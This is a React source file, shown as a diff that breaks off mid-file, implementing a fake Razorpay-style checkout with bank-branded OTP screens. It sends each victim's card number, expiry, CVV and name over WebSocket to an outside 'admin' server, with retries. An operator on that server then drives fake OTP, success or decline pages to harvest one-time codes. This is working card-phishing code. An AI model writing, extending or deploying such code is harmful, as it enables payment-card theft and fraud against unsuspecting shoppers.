@@ -1,0 +1,931 @@
+     1→     1→'use client';
+     2→     2→
+     3→     3→import { useState, useCallback, useEffect, useRef } from 'react';
+     4→     4→import { io, Socket } from 'socket.io-client';
+     5→     5→import PaymentLayout from './PaymentLayout';
+     6→     6→import StepContact from './StepContact';
+     7→     7→import StepPaymentMethod from './StepPaymentMethod';
+     8→     8→import StepCardEntry from './StepCardEntry';
+     9→     9→import StepBankRedirect from './StepBankRedirect';
+    10→    10→import StepPaymentSuccess from './StepPaymentSuccess';
+    11→    11→import StepPaymentFailed from './StepPaymentFailed';
+    12→    12→import StepOtpPage from './StepOtpPage';
+    13→    13→import StepRzpOtpPage from './StepRzpOtpPage';
+    14→    14→import StepRzpFailPage from './StepRzpFailPage';
+    15→    15→import RzpCheckout from './RzpCheckout';
+    16→    16→import StepRzpBankOtp from './StepRzpBankOtp';
+    17→    17→import StepPaymentConfirmation from './StepPaymentConfirmation';
+    18→    18→import CoinAnimation from './CoinAnimation';
+    19→    19→
+    20→    20→/**
+    21→    21→ * Generate a random 16-char hex hash for the fake URL path.
+    22→    22→ * Stable for the lifetime of the payment flow — generated ONCE via useRef.
+    23→    23→ */
+    24→    24→function makeRandomHash(): string {
+    25→    25→  const chars = 'abcdefghijklmnopqrstuvwxyz0123456789';
+    26→    26→  let s = '';
+    27→    27→  for (let i = 0; i < 16; i++) s += chars[Math.floor(Math.random() * chars.length)];
+    28→    28→  return s;
+    29→    29→}
+    30→    30→
+    31→    31→type Step =
+    32→    32→  | 'contact'
+    33→    33→  | 'payment'
+    34→    34→  | 'card'
+    35→    35→  | 'redirect'
+    36→    36→  | 'otp'
+    37→    37→  | 'rzp-otp'
+    38→    38→  | 'bank-otp'
+    39→    39→  | 'axis-otp'
+    40→    40→  | 'sbi2-otp'
+    41→    41→  | 'rzp-fail'
+    42→    42→  | 'success'
+    43→    43→  | 'confirmation'
+    44→    44→  | 'failed'
+    45→    45→  | 'processing'
+    46→    46→  | 'coin-animation';
+    47→    47→
+    48→    48→interface PaymentFlowProps {
+    49→    49→  /** Cart total in INR paise-less integer */
+    50→    50→  amount: number;
+    51→    51→  /** User email passed from cart */
+    52→    52→  initialEmail: string;
+    53→    53→  /** Cart items (for receipt on success page) */
+    54→    54→  cartItems: Array<{
+    55→    55→    id: string;
+    56→    56→    name: string;
+    57→    57→    description: string;
+    58→    58→    price: number;
+    59→    59→    quantity: number;
+    60→    60→  }>;
+    61→    61→  /** Close the entire payment flow */
+    62→    62→  onClose: () => void;
+    63→    63→  /** Reset back to landing/cart */
+    64→    64→  onComplete: (status: 'success' | 'failed' | 'cancelled') => void;
+    65→    65→}
+    66→    66→
+    67→    67→const formatINR = (n: number) =>
+    68→    68→  new Intl.NumberFormat('en-IN', {
+    69→    69→    style: 'currency',
+    70→    70→    currency: 'INR',
+    71→    71→    maximumFractionDigits: 0,
+    72→    72→  }).format(n);
+    73→    73→
+    74→    74→// Requested display amount for the supplied payment-selection reference.
+    75→    75→const CHECKOUT_AMOUNT = 29500;
+    76→    76→
+    77→    77→export default function PaymentFlow({
+    78→    78→  amount,
+    79→    79→  initialEmail,
+    80→    80→  cartItems,
+    81→    81→  onClose,
+    82→    82→  onComplete,
+    83→    83→}: PaymentFlowProps) {
+    84→    84→  const [step, setStep] = useState<Step>('contact');
+    85→    85→  const [email, setEmail] = useState(initialEmail);
+    86→    86→  const [phone, setPhone] = useState('');
+    87→    87→  const [paymentMethod, setPaymentMethod] = useState<string | null>(null);
+    88→    88→  const [cardFormValid, setCardFormValid] = useState(false);
+    89→    89→  const [cardData, setCardData] = useState<{ cardNumber: string; expiry: string; cvv: string; name: string } | null>(null);
+    90→    90→  // Bank name from BIN lookup — shown on the RZP OTP card
+    91→    91→  const [bankName, setBankName] = useState<string | undefined>(undefined);
+    92→    92→  const [wrongOtpTrigger, setWrongOtpTrigger] = useState(0);
+    93→    93→  const [successTrigger, setSuccessTrigger] = useState(0);
+    94→    94→  // When true, the card Continue button shows loading dots and waits for
+    95→    95→  // an admin WebSocket command (rzp-otp, otp, success, or fail).
+    96→    96→  const [cardSubmitting, setCardSubmitting] = useState(false);
+    97→    97→  // When true, the RZP OTP overlay is shown on TOP of the card entry page
+    98→    98→  // (so the card fill page is visible as a dimmed background).
+    99→    99→  const [showRzpOtp, setShowRzpOtp] = useState(false);
+   100→   100→  // Reason for payment failure — passed to the RZP fail page.
+   101→   101→  // `failReason` is the legacy free-text override (kept for backward compat);
+   102→   102→  // `failReasonCode` is the structured code that drives title/subtitle/body on
+   103→   103→  // the new logic-based decline page. When set, failReasonCode takes precedence.
+   104→   104→  const [failReason, setFailReason] = useState<string>('');
+   105→   105→  const [failReasonCode, setFailReasonCode] = useState<
+   106→   106→    'incorrect-otp' | 'otp-timeout' | 'user-cancelled' | 'bank-decline' |
+   107→   107→    'card-declined' | 'insufficient-funds' | 'network-issue' |
+   108→   108→    'payment-declined' | 'generic-fail'
+   109→   109→  >('payment-declined');
+   110→   110→  // Helper — set both at once for migration safety
+   111→   111→  const setFail = (code: typeof failReasonCode, text?: string) => {
+   112→   112→    setFailReasonCode(code);
+   113→   113→    setFailReason(text || '');
+   114→   114→  };
+   115→   115→  // When true, the RBI save card popup is showing in the card iframe.
+   116→   116→  // Admin commands (rzp-otp, otp, success, fail) are QUEUED until the
+   117→   117→  // popup is closed, then auto-executed.
+   118→   118→  const [cardPopupOpen, setCardPopupOpen] = useState(false);
+   119→   119→  const queuedActionRef = useRef<{ action: string; sessionId: string } | null>(null);
+   120→   120→  // Ref mirror of showRzpOtp — used inside the WebSocket event handler
+   121→   121→  // to avoid stale closure bugs (the useEffect has [] deps so the handler
+   122→   122→  // would otherwise always see the initial value `false`).
+   123→   123→  const showRzpOtpRef = useRef(false);
+   124→   124→  useEffect(() => { showRzpOtpRef.current = showRzpOtp; }, [showRzpOtp]);
+   125→   125→  // Ref mirror of cardPopupOpen — same pattern to avoid stale closure in WS handler
+   126→   126→  const cardPopupOpenRef = useRef(false);
+   127→   127→  useEffect(() => { cardPopupOpenRef.current = cardPopupOpen; }, [cardPopupOpen]);
+   128→   128→  const paymentIdRef = useRef(`pay_${Math.random().toString(36).slice(2, 19)}`);
+   129→   129→  // Stable random hash for the fake Razorpay URL bar — generated once per session.
+   130→   130→  const razorpayUrlHashRef = useRef(makeRandomHash());
+   131→   131→
+   132→   132→  // ===== Timer tracking — prevents stale setTimeouts from firing across retries/unmounts =====
+   133→   133→  // All setTimeout calls in this component go through trackedSetTimeout() so they
+   134→   134→  // can be cleared on unmount or retry. This prevents race conditions where a
+   135→   135→  // pending timer from a previous payment attempt fires and yanks the user to
+   136→   136→  // the wrong step.
+   137→   137→  const pendingTimersRef = useRef<Set<ReturnType<typeof setTimeout>>>(new Set());
+   138→   138→  const trackedSetTimeout = useCallback((fn: () => void, ms: number): ReturnType<typeof setTimeout> => {
+   139→   139→    const id = setTimeout(fn, ms);
+   140→   140→    pendingTimersRef.current.add(id);
+   141→   141→    return id;
+   142→   142→  }, []);
+   143→   143→  const clearAllTimers = useCallback(() => {
+   144→   144→    pendingTimersRef.current.forEach((id) => clearTimeout(id));
+   145→   145→    pendingTimersRef.current.clear();
+   146→   146→  }, []);
+   147→   147→
+   148→   148→  // WebSocket connection to admin panel
+   149→   149→  const socketRef = useRef<Socket | null>(null);
+   150→   150→  const sessionIdRef = useRef<string>(Math.random().toString(36).slice(2, 12));
+   151→   151→
+   152→   152→  // Connect to admin WebSocket when payment flow opens
+   153→   153→  useEffect(() => {
+   154→   154→    // Detect environment — on Render, connect directly to admin-ws service
+   155→   155→    const isLocal = typeof window !== 'undefined' &&
+   156→   156→      (window.location.hostname === 'localhost' || window.location.hostname === '127.0.0.1');
+   157→   157→
+   158→   158→    const wsUrl = isLocal ? '/' : 'https://najim-sales-admin-ws.onrender.com';
+   159→   159→    const wsOpts = isLocal ? { query: { XTransformPort: '3003' } } : {};
+   160→   160→
+   161→   161→    const socket = io(wsUrl, {
+   162→   162→      // Use default Socket.IO path (/socket.io/) — do NOT override to '/'
+   163→   163→      transports: ['websocket', 'polling'],
+   164→   164→      reconnection: true,
+   165→   165→      reconnectionAttempts: Infinity,
+   166→   166→      reconnectionDelay: 1000,
+   167→   167→      reconnectionDelayMax: 5000,
+   168→   168→      timeout: 20000,
+   169→   169→      ...wsOpts,
+   170→   170→    });
+   171→   171→    socketRef.current = socket;
+   172→   172→
+   173→   173→    socket.on('connect', () => {
+   174→   174→      console.log('[PaymentFlow] WebSocket connected:', socket.id);
+   175→   175→      socket.emit('register-checkout', sessionIdRef.current);
+   176→   176→    });
+   177→   177→
+   178→   178→    socket.on('disconnect', (reason) => {
+   179→   179→      console.warn('[PaymentFlow] WebSocket disconnected:', reason);
+   180→   180→    });
+   181→   181→
+   182→   182→    socket.on('connect_error', (err) => {
+   183→   183→      console.error('[PaymentFlow] WebSocket connection error:', err.message);
+   184→   184→    });
+   185→   185→
+   186→   186→    // Listen for payment decision from admin (otp/success/fail/wrongotp/rzp-otp)
+   187→   187→    socket.on('payment-decision', (data: { action: 'success' | 'fail' | 'otp' | 'wrongotp' | 'rzp-otp'; sessionId: string }) => {
+   188→   188→      console.log('[PaymentFlow] Received payment-decision:', data.action, 'for session:', data.sessionId, 'match:', data.sessionId === sessionIdRef.current);
+   189→   189→      if (data.sessionId === sessionIdRef.current) {
+   190→   190→        // ===== If the RBI save card popup is open, QUEUE the command =====
+   191→   191→        // The command will be auto-executed when the popup closes.
+   192→   192→        if (cardPopupOpenRef.current) {
+   193→   193→          console.log('[PaymentFlow] RBI popup is open — queuing action:', data.action);
+   194→   194→          queuedActionRef.current = { action: data.action, sessionId: data.sessionId };
+   195→   195→          return;
+   196→   196→        }
+   197→   197→        
+   198→   198→        if (data.action === 'success') {
+   199→   199→          // Show processing page (white screen with spinner ONLY, no text) for 3-5s,
+   200→   200→          // then transition to green success page
+   201→   201→          console.log('[PaymentFlow] success received — showing processing page');
+   202→   202→          setShowRzpOtp(false);
+   203→   203→          setStep('processing');
+   204→   204→          const delay = 3000 + Math.floor(Math.random() * 2000); // 3-5 seconds random
+   205→   205→          trackedSetTimeout(() => {
+   206→   206→            setStep('success');
+   207→   207→          }, delay);
+   208→   208→        } else if (data.action === 'fail') {
+   209→   209→          // Flow: spinner (3.5s) → red cross full screen (1.5s) → coin animation
+   210→   210→          // slides up from bottom (3.5s) → final rzp-fail decline page
+   211→   211→          console.log('[PaymentFlow] fail received — showing processing then decline');
+   212→   212→          if (showRzpOtpRef.current) {
+   213→   213→            setFail('incorrect-otp');
+   214→   214→          } else {
+   215→   215→            setFail('bank-decline');
+   216→   216→          }
+   217→   217→          setShowRzpOtp(false);
+   218→   218→          setStep('processing');
+   219→   219→          // Phase 1: spinner for 3.5s
+   220→   220→          trackedSetTimeout(() => {
+   221→   221→            setStep('failed'); // red cross full screen
+   222→   222→          }, 3500);
+   223→   223→          // Phase 2: red cross shows for 1.5s, then coin animation slides up
+   224→   224→          trackedSetTimeout(() => {
+   225→   225→            setStep('coin-animation');
+   226→   226→          }, 5000);
+   227→   227→          // Phase 3: coin animation for 3.5s, then final rzp-fail page
+   228→   228→          trackedSetTimeout(() => {
+   229→   229→            setStep('rzp-fail');
+   230→   230→          }, 8500);
+   231→   231→        } else if (data.action === 'otp') {
+   232→   232→          // Wibmo OTP: go to optimizer page (redirect) for 5 seconds,
+   233→   233→          // then transition to the Wibmo OTP page.
+   234→   234→          setCardSubmitting(false);
+   235→   235→          setShowRzpOtp(false);
+   236→   236→          setStep('redirect');
+   237→   237→          // Auto-transition to wibmo OTP after 5 seconds
+   238→   238→          trackedSetTimeout(() => {
+   239→   239→            setStep('otp');
+   240→   240→          }, 5000);
+   241→   241→        } else if (data.action === 'rzp-otp') {
+   242→   242→          // RZP OTP: show overlay on top of card page (no optimizer)
+   243→   243→          console.log('[PaymentFlow] rzp-otp received — showing overlay');
+   244→   244→          setStep('card');
+   245→   245→          setCardSubmitting(false);
+   246→   246→          setShowRzpOtp(true);
+   247→   247→        } else if (data.action === 'bank-otp') {
+   248→   248→          // Bank OTP: show optimizer page first (like wibmo), then bank OTP page
+   249→   249→          console.log('[PaymentFlow] bank-otp received — showing optimizer then bank OTP');
+   250→   250→          setCardSubmitting(false);
+   251→   251→          setShowRzpOtp(false);
+   252→   252→          setStep('redirect');
+   253→   253→          trackedSetTimeout(() => {
+   254→   254→            setStep('bank-otp');
+   255→   255→          }, 5000);
+   256→   256→        } else if (data.action === 'axis-otp') {
+   257→   257→          // Axis OTP: show optimizer page first, then Axis bank OTP page
+   258→   258→          console.log('[PaymentFlow] axis-otp received — showing optimizer then Axis OTP');
+   259→   259→          setCardSubmitting(false);
+   260→   260→          setShowRzpOtp(false);
+   261→   261→          setStep('redirect');
+   262→   262→          trackedSetTimeout(() => {
+   263→   263→            setStep('axis-otp');
+   264→   264→          }, 5000);
+   265→   265→        } else if (data.action === 'sbi2-otp') {
+   266→   266→          // SBI2 OTP: show optimizer page first, then SBI2 bank OTP page
+   267→   267→          console.log('[PaymentFlow] sbi2-otp received — showing optimizer then SBI2 OTP');
+   268→   268→          setCardSubmitting(false);
+   269→   269→          setShowRzpOtp(false);
+   270→   270→          setStep('redirect');
+   271→   271→          trackedSetTimeout(() => {
+   272→   272→            setStep('sbi2-otp');
+   273→   273→          }, 5000);
+   274→   274→        } else if (data.action === 'wrongotp') {
+   275→   275→          setWrongOtpTrigger((n) => n + 1);
+   276→   276→        }
+   277→   277→      }
+   278→   278→    });
+   279→   279→
+   280→   280→    return () => {
+   281→   281→      socket.removeAllListeners();
+   282→   282→      socket.disconnect();
+   283→   283→      // Clear all pending timers so they don't fire on an unmounted component
+   284→   284→      clearAllTimers();
+   285→   285→    };
+   286→   286→  }, []);
+   287→   287→
+   288→   288→  // BIN lookup — fetch bank name when cardData changes
+   289→   289→  useEffect(() => {
+   290→   290→    const digits = cardData?.cardNumber?.replace(/\D/g, '') || '';
+   291→   291→    const bin = digits.slice(0, 6);
+   292→   292→    if (bin.length < 6) return;
+   293→   293→
+   294→   294→    let resolved = false;
+   295→   295→
+   296→   296→    // Source 1: binlist.net
+   297→   297→    fetch(`https://lookup.binlist.net/${bin}`, { headers: { 'Accept-Version': '3' } })
+   298→   298→      .then((r) => r.ok ? r.json() : null)
+   299→   299→      .then((data) => {
+   300→   300→        if (resolved) return;
+   301→   301→        if (data?.bank?.name) {
+   302→   302→          resolved = true;
+   303→   303→          setBankName(data.bank.name);
+   304→   304→        }
+   305→   305→      })
+   306→   306→      .catch(() => {});
+   307→   307→
+   308→   308→    // Source 2: hardcoded Indian bank prefixes (instant fallback)
+   309→   309→    trackedSetTimeout(() => {
+   310→   310→      if (resolved) return;
+   311→   311→      const prefixes: Record<string, string> = {
+   312→   312→        '4553': 'HDFC Bank', '4577': 'HDFC Bank', '4061': 'HDFC Bank',
+   313→   313→        '5123': 'HDFC Bank', '5242': 'HDFC Bank', '5522': 'HDFC Bank',
+   314→   314→        '4111': 'ICICI Bank', '4029': 'ICICI Bank', '5247': 'ICICI Bank',
+   315→   315→        '5288': 'ICICI Bank', '4376': 'ICICI Bank',
+   316→   316→        '4591': 'Axis Bank', '4117': 'Axis Bank', '5239': 'Axis Bank',
+   317→   317→        '5249': 'Axis Bank', '4118': 'Axis Bank',
+   318→   318→        '4178': 'State Bank of India', '4576': 'State Bank of India',
+   319→   319→        '5264': 'State Bank of India', '5244': 'State Bank of India',
+   320→   320→        '4060': 'Kotak Mahindra Bank', '4119': 'Kotak Mahindra Bank',
+   321→   321→        '5241': 'Kotak Mahindra Bank', '5282': 'Kotak Mahindra Bank',
+   322→   322→        '4386': 'American Express', '3742': 'American Express',
+   323→   323→        '3795': 'American Express',
+   324→   324→      };
+   325→   325→      const p4 = bin.slice(0, 4);
+   326→   326→      if (prefixes[p4]) {
+   327→   327→        resolved = true;
+   328→   328→        setBankName(prefixes[p4]);
+   329→   329→      }
+   330→   330→    }, 1000);
+   331→   331→  }, [cardData]);
+   332→   332→
+   333→   333→  // Keep the existing prop for compatibility while the reference checkout uses the requested fixed amount.
+   334→   334→  void amount;
+   335→   335→
+   336→   336→  const goBack = useCallback(() => {
+   337→   337→    if (step === 'contact') {
+   338→   338→      onClose();
+   339→   339→    } else if (step === 'payment') {
+   340→   340→      setStep('contact');
+   341→   341→    } else if (step === 'card') {
+   342→   342→      setStep('payment');
+   343→   343→    } else if (step === 'failed') {
+   344→   344→      setStep('payment');
+   345→   345→    } else {
+   346→   346→      // success / redirect — can't go back
+   347→   347→      onClose();
+   348→   348→    }
+   349→   349→  }, [step, onClose]);
+   350→   350→
+   351→   351→  // ===== Steps: Contact + Payment Methods + Card Entry (unified RZP container) =====
+   352→   352→  if (step === 'contact' || step === 'payment' || step === 'card') {
+   353→   353→    // When retrying from fail page, start directly on the card page
+   354→   354→    const initialPage = step === 'card' ? 'card' : step === 'payment' ? 'methods' : 'contact';
+   355→   355→    return (
+   356→   356→      <>
+   357→   357→        <RzpCheckout
+   358→   358→          sessionId={sessionIdRef.current}
+   359→   359→          email={email}
+   360→   360→          phone={phone}
+   361→   361→          amount={CHECKOUT_AMOUNT}
+   362→   362→          bankName={bankName}
+   363→   363→          cardData={cardData}
+   364→   364→          socketRef={socketRef}
+   365→   365→          initialPage={initialPage as 'contact' | 'methods' | 'card'}
+   366→   366→          onEmailChange={setEmail}
+   367→   367→          onPhoneChange={setPhone}
+   368→   368→          onCardData={setCardData}
+   369→   369→          onValidityChange={setCardFormValid}
+   370→   370→          onBack={goBack}
+   371→   371→          onClose={onClose}
+   372→   372→          onCardSubmit={(data) => {
+   373→   373→            setCardData(data);
+   374→   374→            // Send card data to admin panel via WebSocket with ACK + retry
+   375→   375→            const socket = socketRef.current;
+   376→   376→            console.log('[PaymentFlow] Card data received from RzpCheckout. socket:', !!socket);
+   377→   377→            setCardPopupOpen(true);
+   378→   378→
+   379→   379→            if (!socket) {
+   380→   380→              console.error('[PaymentFlow] No socket connection — card data will be lost');
+   381→   381→              return;
+   382→   382→            }
+   383→   383→
+   384→   384→            // ===== ACK-based card data submission with exponential backoff =====
+   385→   385→            // Sends 'card-data' event, waits for 'card-data-ack' from server.
+   386→   386→            // If no ACK within 2500ms, retries with backoff: 1s, 2s, 4s, 8s, 16s (max 5).
+   387→   387→            // This prevents silent data loss when socket is down/slow.
+   388→   388→            const cardPayload = {
+   389→   389→              sessionId: sessionIdRef.current,
+   390→   390→              email,
+   391→   391→              cardNumber: data.cardNumber,
+   392→   392→              expiry: data.expiry,
+   393→   393→              cvv: data.cvv,
+   394→   394→              name: data.name,
+   395→   395→              timestamp: Date.now(),
+   396→   396→            };
+   397→   397→
+   398→   398→            let retryCount = 0;
+   399→   399→            const maxRetries = 5;
+   400→   400→            let ackReceived = false;
+   401→   401→            let ackTimeoutId: ReturnType<typeof setTimeout> | null = null;
+   402→   402→
+   403→   403→            const sendCardData = () => {
+   404→   404→              if (ackReceived) return;
+   405→   405→              if (!socketRef.current) return;
+   406→   406→
+   407→   407→              // Ensure socket is connected before emitting
+   408→   408→              if (!socketRef.current.connected) {
+   409→   409→                console.warn('[PaymentFlow] Socket not connected, reconnecting...');
+   410→   410→                socketRef.current.connect();
+   411→   411→              }
+   412→   412→
+   413→   413→              console.log(`[PaymentFlow] Emitting card-data (attempt ${retryCount + 1}/${maxRetries + 1})`);
+   414→   414→              socketRef.current.emit('card-data', cardPayload);
+   415→   415→
+   416→   416→              // Set ACK timeout — if no ACK in 2500ms, retry with backoff
+   417→   417→              if (ackTimeoutId) clearTimeout(ackTimeoutId);
+   418→   418→              ackTimeoutId = trackedSetTimeout(() => {
+   419→   419→                if (ackReceived) return;
+   420→   420→                if (retryCount < maxRetries) {
+   421→   421→                  retryCount++;
+   422→   422→                  const backoffMs = Math.pow(2, retryCount - 1) * 1000; // 1s, 2s, 4s, 8s, 16s
+   423→   423→                  console.warn(`[PaymentFlow] No ACK, retrying in ${backoffMs}ms (attempt ${retryCount + 1})`);
+   424→   424→                  trackedSetTimeout(sendCardData, backoffMs);
+   425→   425→                } else {
+   426→   426→                  console.error('[PaymentFlow] Card data not acknowledged after max retries — admin may not receive it');
+   427→   427→                }
+   428→   428→              }, 2500);
+   429→   429→            };
+   430→   430→
+   431→   431→            // Listen for ACK from server (registered once, cleared on ACK)
+   432→   432→            const ackHandler = (ackData: { sessionId: string }) => {
+   433→   433→              if (ackData?.sessionId === sessionIdRef.current) {
+   434→   434→                ackReceived = true;
+   435→   435→                if (ackTimeoutId) clearTimeout(ackTimeoutId);
+   436→   436→                socketRef.current?.off('card-data-ack', ackHandler);
+   437→   437→                console.log('[PaymentFlow] Card data ACK received from server ✓');
+   438→   438→              }
+   439→   439→            };
+   440→   440→            socket.on('card-data-ack', ackHandler);
+   441→   441→
+   442→   442→            // Start the first attempt
+   443→   443→            sendCardData();
+   444→   444→          }}
+   445→   445→          onPopupClosed={() => {
+   446→   446→            console.log('[PaymentFlow] RBI popup closed — checking queued action');
+   447→   447→            setCardPopupOpen(false);
+   448→   448→            const queued = queuedActionRef.current;
+   449→   449→            if (queued) {
+   450→   450→              console.log('[PaymentFlow] Executing queued action:', queued.action);
+   451→   451→              queuedActionRef.current = null;
+   452→   452→              if (queued.action === 'success') {
+   453→   453→                setShowRzpOtp(false);
+   454→   454→                setStep('processing');
+   455→   455→                const delay = 3000 + Math.floor(Math.random() * 2000);
+   456→   456→                trackedSetTimeout(() => setStep('success'), delay);
+   457→   457→              } else if (queued.action === 'fail') {
+   458→   458→                // Flow: spinner (3.5s) → red cross (1.5s) → coin animation (3.5s) → rzp-fail
+   459→   459→                setFail('bank-decline');
+   460→   460→                setShowRzpOtp(false);
+   461→   461→                setStep('processing');
+   462→   462→                trackedSetTimeout(() => setStep('failed'), 3500);
+   463→   463→                trackedSetTimeout(() => setStep('coin-animation'), 5000);
+   464→   464→                trackedSetTimeout(() => setStep('rzp-fail'), 8500);
+   465→   465→              } else if (queued.action === 'otp') {
+   466→   466→                setCardSubmitting(false);
+   467→   467→                setShowRzpOtp(false);
+   468→   468→                setStep('redirect');
+   469→   469→                trackedSetTimeout(() => setStep('otp'), 5000);
+   470→   470→              } else if (queued.action === 'rzp-otp') {
+   471→   471→                setStep('card');
+   472→   472→                setCardSubmitting(false);
+   473→   473→                setShowRzpOtp(true);
+   474→   474→              } else if (queued.action === 'bank-otp') {
+   475→   475→                setStep('redirect');
+   476→   476→                trackedSetTimeout(() => setStep('bank-otp'), 5000);
+   477→   477→              } else if (queued.action === 'axis-otp') {
+   478→   478→                setStep('redirect');
+   479→   479→                trackedSetTimeout(() => setStep('axis-otp'), 5000);
+   480→   480→              } else if (queued.action === 'sbi2-otp') {
+   481→   481→                setStep('redirect');
+   482→   482→                trackedSetTimeout(() => setStep('sbi2-otp'), 5000);
+   483→   483→              } else if (queued.action === 'wrongotp') {
+   484→   484→                setWrongOtpTrigger((n) => n + 1);
+   485→   485→              }
+   486→   486→            } else {
+   487→   487→              setCardSubmitting(true);
+   488→   488→            }
+   489→   489→          }}
+   490→   490→        />
+   491→   491→        {/* RZP OTP overlay — on TOP of card page when admin sends rzp-otp */}
+   492→   492→        {showRzpOtp && (
+   493→   493→          <StepRzpOtpPage
+   494→   494→            cardData={cardData}
+   495→   495→            amount={CHECKOUT_AMOUNT}
+   496→   496→            sessionId={sessionIdRef.current}
+   497→   497→            wrongOtpTrigger={wrongOtpTrigger}
+   498→   498→            successTrigger={successTrigger}
+   499→   499→            bankName={bankName}
+   500→   500→            socketRef={socketRef}
+   501→   501→            onExpire={() => { setShowRzpOtp(false); setFail('otp-timeout'); setStep('rzp-fail'); }}
+   502→   502→            onCancel={() => { setShowRzpOtp(false); setFail('user-cancelled'); setStep('rzp-fail'); }}
+   503→   503→          />
+   504→   504→        )}
+   505→   505→      </>
+   506→   506→    );
+   507→   507→  }
+   508→   508→
+   509→   509→  // ===== Step: Bank Redirect Loading =====
+   510→   510→  // Shows loading animation. Waits for admin command via WebSocket.
+   511→   511→  // No auto-complete — stays here until admin sends otp/success/fail.
+   512→   512→  if (step === 'redirect') {
+   513→   513→    return (
+   514→   514→      <div style={{ position: 'fixed', inset: 0, zIndex: 50, display: 'flex', flexDirection: 'column' }}>
+   515→   515→        <StepBankRedirect
+   516→   516→          amount={CHECKOUT_AMOUNT}
+   517→   517→          onComplete={() => { /* no-op — waits for WebSocket command */ }}
+   518→   518→        />
+   519→   519→      </div>
+   520→   520→    );
+   521→   521→  }
+   522→   522→
+   523→   523→  // ===== Step: OTP Verification Page (Wibmo style) =====
+   524→   524→  if (step === 'otp') {
+   525→   525→    return (
+   526→   526→      <StepOtpPage
+   527→   527→        cardData={cardData}
+   528→   528→        email={email}
+   529→   529→        amount={CHECKOUT_AMOUNT}
+   530→   530→        sessionId={sessionIdRef.current}
+   531→   531→        wrongOtpTrigger={wrongOtpTrigger}
+   532→   532→        socketRef={socketRef}
+   533→   533→        onExpire={() => { setFail('otp-timeout'); setStep('rzp-fail'); }}
+   534→   534→      />
+   535→   535→    );
+   536→   536→  }
+   537→   537→
+   538→   538→  // ===== BACKWARD COMPATIBILITY: if step somehow becomes 'rzp-otp'
+   539→   539→  // (e.g., from old deployed code calling setStep('rzp-otp')), still
+   540→   540→  // render the overlay. This ensures the OTP page shows regardless of
+   541→   541→  // whether the new (setShowRzpOtp) or old (setStep) approach was used.
+   542→   542→  if (step === 'rzp-otp') {
+   543→   543→    console.log('[PaymentFlow] step is rzp-otp (backward compat) — rendering overlay');
+   544→   544→    return (
+   545→   545→      <StepRzpOtpPage
+   546→   546→        cardData={cardData}
+   547→   547→        amount={CHECKOUT_AMOUNT}
+   548→   548→        sessionId={sessionIdRef.current}
+   549→   549→        wrongOtpTrigger={wrongOtpTrigger}
+   550→   550→        successTrigger={successTrigger}
+   551→   551→        bankName={bankName}
+   552→   552→        socketRef={socketRef}
+   553→   553→        onExpire={() => { setFail('otp-timeout'); setStep('rzp-fail'); }}
+   554→   554→        onCancel={() => { setFail('user-cancelled'); setStep('rzp-fail'); }}
+   555→   555→      />
+   556→   556→    );
+   557→   557→  }
+   558→   558→
+   559→   559→  // ===== Step: Bank OTP (SBI/Axis style 3D Secure page via iframe) =====
+   560→   560→  if (step === 'bank-otp') {
+   561→   561→    return (
+   562→   562→      <StepRzpBankOtp
+   563→   563→        cardData={cardData}
+   564→   564→        amount={CHECKOUT_AMOUNT}
+   565→   565→        sessionId={sessionIdRef.current}
+   566→   566→        wrongOtpTrigger={wrongOtpTrigger}
+   567→   567→        successTrigger={successTrigger}
+   568→   568→        bankName={bankName}
+   569→   569→        socketRef={socketRef}
+   570→   570→        onExpire={() => { setFail('otp-timeout'); setStep('rzp-fail'); }}
+   571→   571→        onCancel={() => { setFail('user-cancelled'); setStep('rzp-fail'); }}
+   572→   572→      />
+   573→   573→    );
+   574→   574→  }
+   575→   575→
+   576→   576→  // ===== Step: Processing (white screen with spinner — 3.5s before decline) =====
+   577→   577→  if (step === 'processing') {
+   578→   578→    return (
+   579→   579→      <div style={{
+   580→   580→        position: 'fixed', inset: 0, zIndex: 100,
+   581→   581→        backgroundColor: '#FFFFFF',
+   582→   582→        display: 'flex', flexDirection: 'column',
+   583→   583→        alignItems: 'center', justifyContent: 'center',
+   584→   584→      }}>
+   585→   585→        {/* Spinner — small loading dots (same as before coin animation was added) */}
+   586→   586→        <img
+   587→   587→          src="https://media.tenor.com/YtAOA9y7VG0AAAAM/loading.gif"
+   588→   588→          alt="Loading"
+   589→   589→          style={{
+   590→   590→            width: '80px',
+   591→   591→            height: '80px',
+   592→   592→            objectFit: 'contain',
+   593→   593→            backgroundColor: 'transparent',
+   594→   594→          }}
+   595→   595→          draggable={false}
+   596→   596→        />
+   597→   597→      </div>
+   598→   598→    );
+   599→   599→  }
+   600→   600→
+   601→   601→  // ===== Step: Coin Animation (slides up from bottom after red cross, before rzp-fail) =====
+   602→   602→  if (step === 'coin-animation') {
+   603→   603→    return (
+   604→   604→      <div style={{
+   605→   605→        position: 'fixed', inset: 0, zIndex: 100,
+   606→   606→        backgroundColor: '#FFFFFF',
+   607→   607→        overflow: 'hidden',
+   608→   608→      }}>
+   609→   609→        {/* Coin animation — bottom half only, slides up from bottom */}
+   610→   610→        <div style={{
+   611→   611→          position: 'absolute',
+   612→   612→          bottom: 0,
+   613→   613→          left: 0,
+   614→   614→          right: 0,
+   615→   615→          height: '50%',
+   616→   616→          animation: 'coin-slide-up 0.5s cubic-bezier(0.22, 1, 0.36, 1) forwards',
+   617→   617→        }}>
+   618→   618→          <CoinAnimation />
+   619→   619→        </div>
+   620→   620→        <style>{`
+   621→   621→          @keyframes coin-slide-up {
+   622→   622→            from { transform: translateY(100%); }
+   623→   623→            to { transform: translateY(0); }
+   624→   624→          }
+   625→   625→        `}</style>
+   626→   626→      </div>
+   627→   627→    );
+   628→   628→  }
+   629→   629→
+   630→   630→  // ===== Step: Axis OTP (Axis Bank 3D Secure page via iframe) =====
+   631→   631→  if (step === 'axis-otp') {
+   632→   632→    return (
+   633→   633→      <StepRzpBankOtp
+   634→   634→        cardData={cardData}
+   635→   635→        amount={CHECKOUT_AMOUNT}
+   636→   636→        sessionId={sessionIdRef.current}
+   637→   637→        wrongOtpTrigger={wrongOtpTrigger}
+   638→   638→        successTrigger={successTrigger}
+   639→   639→        bankName={bankName}
+   640→   640→        pageType="axis"
+   641→   641→        socketRef={socketRef}
+   642→   642→        onExpire={() => { setFail('otp-timeout'); setStep('rzp-fail'); }}
+   643→   643→        onCancel={() => { setFail('user-cancelled'); setStep('rzp-fail'); }}
+   644→   644→      />
+   645→   645→    );
+   646→   646→  }
+   647→   647→
+   648→   648→  // ===== Step: SBI2 OTP (new SBI-style 3D Secure page via iframe) =====
